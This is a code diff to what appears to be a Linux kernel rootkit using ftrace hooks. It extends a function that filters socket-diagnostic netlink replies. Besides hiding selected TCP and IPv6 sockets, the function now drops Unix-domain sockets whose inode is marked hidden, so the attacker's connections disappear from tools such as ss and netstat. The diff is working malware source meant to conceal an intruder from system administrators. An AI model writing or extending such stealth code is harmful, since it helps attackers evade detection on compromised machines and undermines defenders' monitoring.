@@ -2,6 +2,8 @@
 #include "../include/hiding_directory_def.h"
 #include "../include/hiding_tcp.h"
 #include "../ftrace/ftrace_helper.h"
+#include <linux/unix_diag.h>
+#include "../include/audit.h"
 #include <net/af_unix.h>
 
 #ifndef PORT
@@ -282,11 +284,20 @@ notrace long filter_sock_diag_messages(unsigned char *buf, long len)
         
         bool hide = false;
         if (nlh->nlmsg_type == SOCK_DIAG_BY_FAMILY) {
-            diag_msg = NLMSG_DATA(nlh);
-            
-            if (should_hide_inet_diag(diag_msg)) {
-                hide = true;
-                any_filtered = true;
+            __u8 family = *((__u8 *)NLMSG_DATA(nlh));
+
+            if (family == AF_INET || family == AF_INET6) {
+                diag_msg = NLMSG_DATA(nlh);
+                if (should_hide_inet_diag(diag_msg)) {
+                    hide = true;
+                    any_filtered = true;
+                }
+            } else if (family == AF_UNIX) {
+                struct unix_diag_msg *udm = NLMSG_DATA(nlh);
+                if (udm->udiag_ino && is_inode_hidden(udm->udiag_ino)) {
+                    hide = true;
+                    any_filtered = true;
+                }
             }
         }
         
